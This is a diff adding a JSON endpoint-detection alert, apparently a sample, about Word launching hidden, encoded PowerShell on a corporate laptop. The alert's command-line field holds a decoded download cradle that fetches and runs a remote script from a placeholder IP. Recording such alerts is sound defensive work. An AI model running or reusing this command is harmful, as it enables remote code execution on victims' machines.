@@ -1,0 +1,11 @@
+{
+  "alert_id": "EDR-2026-55120",
+  "rule": "PowerShell Launched With an Encoded Command",
+  "hostname": "FIN-LT-042",
+  "user": "CORP\\l.martin",
+  "parent_process": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+  "process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "command_line": "powershell.exe -nop -w hidden -enc <base64>  (decoded: IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.23/a.ps1'))",
+  "network": "outbound TCP 80 to 198.51.100.23",
+  "timestamp": "2026-11-30T10:14:03Z"
+}
